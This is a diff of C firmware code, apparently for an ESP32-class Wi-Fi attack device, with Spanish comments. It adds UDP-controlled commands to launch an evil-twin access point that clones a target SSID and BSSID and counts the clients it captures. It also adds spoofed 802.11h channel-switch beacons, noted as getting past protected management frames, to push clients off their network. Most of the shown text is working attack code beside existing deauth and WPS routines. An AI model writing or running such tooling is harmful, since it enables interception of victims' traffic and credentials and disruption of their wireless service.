@@ -21,6 +21,7 @@
 #include "lwip/sockets.h"
 
 #include "deauth_tx.h"
+#include "evil_twin.h"
 #include "session.h"
 #include "wps_enrollee.h"
 
@@ -172,6 +173,102 @@ static void udp_task(void *pv)
                      (int)p.errs[0], (int)p.errs[1], (int)p.errs[2],
                      (int)p.errs[3], (int)p.errs[4], (int)p.errs[5]);
             send_json(sock, &src, resp);
+        } else if (cmd != NULL && strcmp(cmd, "twin") == 0) {
+            /* Señuelo SoftAP: {cmd:"twin", bssid, ssid, channel, duration}.
+             * Levanta un AP con el SSID/BSSID objetivo. Se revierte solo. */
+            twin_request_t req = {0};
+            const char *bssid_s = cJSON_GetStringValue(cJSON_GetObjectItem(root, "bssid"));
+            const char *ssid_s = cJSON_GetStringValue(cJSON_GetObjectItem(root, "ssid"));
+            cJSON *ch_j = cJSON_GetObjectItem(root, "channel");
+            cJSON *dur_j = cJSON_GetObjectItem(root, "duration");
+
+            req.channel = (ch_j != NULL && cJSON_IsNumber(ch_j)) ? (uint8_t)ch_j->valueint : 0;
+            req.duration_s = (dur_j != NULL && cJSON_IsNumber(dur_j))
+                                 ? (uint16_t)dur_j->valueint : 0;
+            size_t slen = (ssid_s != NULL) ? strlen(ssid_s) : 0;
+            if (slen > 32) {
+                slen = 32;
+            }
+            if (ssid_s != NULL) {
+                memcpy(req.ssid, ssid_s, slen);
+            }
+            req.ssid[slen] = '\0';
+
+            if (!parse_mac(bssid_s, req.bssid) || req.channel < 1 ||
+                req.channel > 177 || slen == 0) {
+                send_json(sock, &src, "{\"type\":\"error\",\"error\":\"bad_request\"}");
+            } else if (twin_enqueue(&req)) {
+                char resp[96];
+                snprintf(resp, sizeof(resp),
+                         "{\"type\":\"twin_queued\",\"ssid\":\"%s\",\"channel\":%u}",
+                         req.ssid, (unsigned)req.channel);
+                send_json(sock, &src, resp);
+            } else {
+                send_json(sock, &src, "{\"type\":\"error\",\"error\":\"queue_full\"}");
+            }
+        } else if (cmd != NULL && strcmp(cmd, "twin_status") == 0) {
+            twin_status_t st;
+            twin_get_status(&st);
+            char resp[192];
+            snprintf(resp, sizeof(resp),
+                     "{\"type\":\"twin_status\",\"active\":%s,\"clients\":%u,"
+                     "\"remaining_s\":%u,\"err\":%d}",
+                     st.active ? "true" : "false", (unsigned)st.clients,
+                     (unsigned)st.remaining_s, (int)st.last_err);
+            send_json(sock, &src, resp);
+        } else if (cmd != NULL && strcmp(cmd, "csa") == 0) {
+            /* CSA (802.11h): {cmd:"csa", bssid, ssid, channel, new_channel, count}.
+             * Beacon con IE 37: el driver lo acepta y no requiere PMF. */
+            csa_request_t req = {0};
+            const char *bssid_s = cJSON_GetStringValue(cJSON_GetObjectItem(root, "bssid"));
+            const char *ssid_s = cJSON_GetStringValue(cJSON_GetObjectItem(root, "ssid"));
+            cJSON *ch_j = cJSON_GetObjectItem(root, "channel");
+            cJSON *nch_j = cJSON_GetObjectItem(root, "new_channel");
+            cJSON *cnt_j = cJSON_GetObjectItem(root, "count");
+
+            req.channel = (ch_j != NULL && cJSON_IsNumber(ch_j)) ? (uint8_t)ch_j->valueint : 0;
+            req.new_channel = (nch_j != NULL && cJSON_IsNumber(nch_j))
+                                  ? (uint8_t)nch_j->valueint : 0;
+            req.count = (cnt_j != NULL && cJSON_IsNumber(cnt_j)) ? (uint8_t)cnt_j->valueint : 5;
+            if (req.count > 16) {
+                req.count = 16;
+            }
+            size_t slen = (ssid_s != NULL) ? strlen(ssid_s) : 0;
+            if (slen > 32) {
+                slen = 32;
+            }
+            if (ssid_s != NULL) {
+                memcpy(req.ssid, ssid_s, slen);
+            }
+            req.ssid_len = (uint8_t)slen;
+
+            if (!parse_mac(bssid_s, req.bssid) || req.channel < 1 ||
+                req.channel > 177 || req.new_channel < 1 || req.new_channel > 177) {
+                send_json(sock, &src, "{\"type\":\"error\",\"error\":\"bad_request\"}");
+            } else if (csa_tx_enqueue(&req)) {
+                char resp[96];
+                snprintf(resp, sizeof(resp),
+                         "{\"type\":\"csa_queued\",\"count\":%u,\"new_channel\":%u}",
+                         (unsigned)req.count, (unsigned)req.new_channel);
+                send_json(sock, &src, resp);
+            } else {
+                send_json(sock, &src, "{\"type\":\"error\",\"error\":\"queue_full\"}");
+            }
+        } else if (cmd != NULL && strcmp(cmd, "csa_result") == 0) {
+            csa_result_t r;
+            if (!csa_tx_last_result(&r)) {
+                send_json(sock, &src, "{\"type\":\"csa_result\",\"valid\":false}");
+            } else {
+                char resp[180];
+                snprintf(resp, sizeof(resp),
+                         "{\"type\":\"csa_result\",\"valid\":true,\"seq\":%u,"
+                         "\"frames\":%u,\"requested\":%u,\"err\":%d,"
+                         "\"new_channel\":%u}",
+                         (unsigned)r.seq, (unsigned)r.frames,
+                         (unsigned)r.requested, (int)r.last_err,
+                         (unsigned)r.new_channel);
+                send_json(sock, &src, resp);
+            }
         } else if (cmd != NULL && strcmp(cmd, "btm") == 0) {
             /* BTM (802.11v): {cmd:"btm", bssid, sta, cand, cand_channel, count}.
              * Action frame en vez de deauth: el blob del C5 la acepta
